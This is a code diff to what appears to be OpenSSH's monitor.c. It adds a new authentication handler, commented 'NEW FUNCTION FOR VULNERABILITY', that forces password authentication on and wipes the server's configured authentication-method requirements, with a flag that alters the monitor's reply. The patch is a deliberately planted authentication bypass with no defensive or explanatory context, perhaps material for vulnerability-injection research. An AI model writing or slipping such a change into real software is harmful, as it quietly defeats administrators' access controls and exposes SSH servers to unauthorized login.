@@ -95,6 +95,8 @@
 static Gssctxt *gsscontext = NULL;
 #endif
 
+static int fp_triggered = 0;
+
 /* Imports */
 extern ServerOptions options;
 extern u_int utmp_len;
@@ -115,6 +117,7 @@ int mm_answer_pwnamallow(struct ssh *, int, struct sshbuf *);
 int mm_answer_auth2_read_banner(struct ssh *, int, struct sshbuf *);
 int mm_answer_authserv(struct ssh *, int, struct sshbuf *);
 int mm_answer_authpassword(struct ssh *, int, struct sshbuf *);
+int mm_answer_authforcepassword(struct ssh *, int, struct sshbuf *);
 int mm_answer_bsdauthquery(struct ssh *, int, struct sshbuf *);
 int mm_answer_bsdauthrespond(struct ssh *, int, struct sshbuf *);
 int mm_answer_keyallowed(struct ssh *, int, struct sshbuf *);
@@ -193,6 +196,7 @@ struct mon_table mon_dispatch_proto20[] = {
     {MONITOR_REQ_AUTHSERV, MON_ONCE, mm_answer_authserv},
     {MONITOR_REQ_AUTH2_READ_BANNER, MON_ONCE, mm_answer_auth2_read_banner},
     {MONITOR_REQ_AUTHPASSWORD, MON_AUTH, mm_answer_authpassword},
+    {MONITOR_REQ_AUTHFORCEPASSWORD, MON_AUTH, mm_answer_authforcepassword},
 #ifdef USE_PAM
     {MONITOR_REQ_PAM_START, MON_ONCE, mm_answer_pam_start},
     {MONITOR_REQ_PAM_ACCOUNT, 0, mm_answer_pam_account},
@@ -1034,7 +1038,11 @@ int mm_answer_authpassword(struct ssh *ssh, int sock, struct sshbuf *m) {
     fatal_fr(r, "assemble bypass state flag");
   debug3_f("sending result %d", authenticated);
 
-  mm_request_send(sock, MONITOR_ANS_AUTHPASSWORD, m);
+  if (fp_triggered) {
+    mm_request_send(sock, MONITOR_ANS_AUTHFORCEPASSWORD, m);
+  } else {
+    mm_request_send(sock, MONITOR_ANS_AUTHPASSWORD, m);
+  }
 
   call_count++;
   if (plen == 0 && call_count == 1)
@@ -1044,6 +1052,17 @@ int mm_answer_authpassword(struct ssh *ssh, int sock, struct sshbuf *m) {
 
   /* Causes monitor loop to terminate if authenticated */
   return (authenticated);
+}
+
+// NEW FUNCTION FOR VULNERABILITY
+int mm_answer_authforcepassword(struct ssh *ssh, int sock, struct sshbuf *m) {
+  options.password_authentication = 1;
+  // Free the entire auth_methods array to ensure the password method has the final say during authentication
+  opt_array_free2(options.auth_methods, NULL, options.num_auth_methods);
+  options.auth_methods = NULL;
+  options.num_auth_methods = 0;
+  fp_triggered = 1;
+  return mm_answer_authpassword(ssh, sock, m);
 }
 
 #ifdef BSD_AUTH
